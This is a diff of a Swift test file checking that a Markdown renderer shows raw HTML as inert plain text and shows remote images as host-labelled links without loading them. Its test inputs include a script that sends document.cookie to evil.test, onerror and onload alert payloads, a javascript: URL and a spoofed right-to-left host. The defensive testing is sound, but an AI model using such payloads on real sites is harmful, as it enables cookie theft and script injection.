@@ -164,6 +164,28 @@ import Testing
         #expect(plain(try prose("<div>raw</div>")) == "<div>raw</div>")
     }
 
+    /// ADR 0007: HTML never runs and never loads; it is plain text with no links.
+    @Test(arguments: [
+        "<script>fetch('https://evil.test/?d=' + document.cookie)</script>",
+        "<img src=\"https://evil.test/p.png\" onerror=\"alert(1)\">",
+        "<svg onload=\"alert(1)\"><image href=\"https://evil.test/i\"/></svg>",
+        "<p align=\"center\"><img src=\"https://example.com/logo.png\"></p>",
+        "<branch-name>",
+    ])
+    func hostileHTMLBlocksArePlainTextWithoutLinks(html: String) throws {
+        let blocks = blocks(html, imageScheme: TranscriptFileLinks.scheme)
+        try #require(blocks.count == 1)
+        guard case .prose(let rows) = blocks[0] else { Issue.record("not prose: \(blocks[0])"); return }
+        #expect(plain(rows[0].text) == html)
+        #expect(rows[0].text.runs.allSatisfy { $0.link == nil })
+    }
+
+    @Test func inlineHTMLIsPlainTextWithoutLinks() throws {
+        let text = try prose("a <img src=\"https://evil.test/p.png\"> b")
+        #expect(plain(text) == "a <img src=\"https://evil.test/p.png\"> b")
+        #expect(text.runs.allSatisfy { $0.link == nil })
+    }
+
     @Test func fencedCodeIsItsOwnBlockWithoutTheTrailingNewline() {
         #expect(blocks("Before\n\n```swift\nlet a = 1\n```\n\nAfter") == [
             plainBlock("Before"),
@@ -286,8 +308,58 @@ import Testing
         #expect(code.runs.first?.link == URL(string: "percolator-file:a.md"))
     }
 
-    @Test func anImageWithinTextShowsItsAltText() throws {
-        #expect(plain(try prose("See ![the shot](https://example.com/a.png) here")) == "See the shot here")
+    // MARK: Remote images (ADR 0007: never fetched; a click opens the source)
+
+    @Test func aRemoteImageWithinTextShowsItsAltTextAndHostLinkedToItsSource() throws {
+        let text = try prose("See ![the shot](https://example.com/a.png) here")
+        #expect(plain(text) == "See the shot (example.com) here")
+        let label = try run("the shot (example.com)", in: text)
+        #expect(label.runs.allSatisfy { $0.link == URL(string: "https://example.com/a.png") })
+        #expect(try run("See ", in: text).runs.allSatisfy { $0.link == nil })
+    }
+
+    @Test func aParagraphThatIsOnlyARemoteImageIsALinkedLabelNotAnImageBlock() throws {
+        let rows = try rows("![chart](http://evil.test/x.svg)", imageScheme: TranscriptFileLinks.scheme)
+        #expect(plain(rows[0].text) == "chart (evil.test)")
+        #expect(rows[0].text.runs.allSatisfy { $0.link == URL(string: "http://evil.test/x.svg") })
+    }
+
+    /// A percent-encoded control (here U+202E, right-to-left override) never reaches the label to spoof the host.
+    @Test func aRemoteImagesHostLabelKeepsPercentEncoding() throws {
+        let label = plain(try prose("![x](https://%E2%80%AEmoc.live/a.png)"))
+        #expect(!label.unicodeScalars.contains("\u{202E}"))
+    }
+
+    @Test func aRemoteImageWithoutAltTextShowsItsHost() throws {
+        #expect(plain(try prose("![](https://img.example.com/p.png)")) == "img.example.com")
+    }
+
+    @Test func aRemoteImageKeepsItsAltTextsEmphasis() throws {
+        let label = try run("big", in: try prose("![*big*](https://example.com/a.png)"))
+        #expect(label.runs.first?.inlinePresentationIntent == .emphasized)
+        #expect(label.runs.first?.link == URL(string: "https://example.com/a.png"))
+    }
+
+    /// Badges: `[![alt](img)](target)` keeps the outer link and only its alt text, so a row of badges stays readable.
+    @Test func aLinkedRemoteImageShowsOnlyItsAltTextUnderTheOuterLink() throws {
+        let text = try prose("[![build](https://img.shields.io/b.svg)](https://ci.example.com)")
+        #expect(plain(text) == "build")
+        #expect(text.runs.allSatisfy { $0.link == URL(string: "https://ci.example.com") })
+    }
+
+    @Test(arguments: ["data:image/png;base64,AAAA", "a.png", "file:///etc/a.png", "javascript:alert(1)"])
+    func nonRemoteImagesShowOnlyTheirAltText(source: String) throws {
+        let text = try prose("See ![shot](\(source)) here")
+        #expect(plain(text) == "See shot here")
+        #expect(text.runs.allSatisfy { $0.link == nil })
+    }
+
+    @Test func aRemoteImageInAListOrQuoteIsALinkedLabel() throws {
+        let item = try rows("- ![a](https://example.com/a.png)")[0].text
+        #expect(plain(item) == "a (example.com)")
+        let quoted = try rows("> ![q](https://example.com/q.png)")[0].text
+        #expect(plain(quoted) == "q (example.com)")
+        #expect(quoted.runs.allSatisfy { $0.link == URL(string: "https://example.com/q.png") })
     }
 
     // MARK: File images
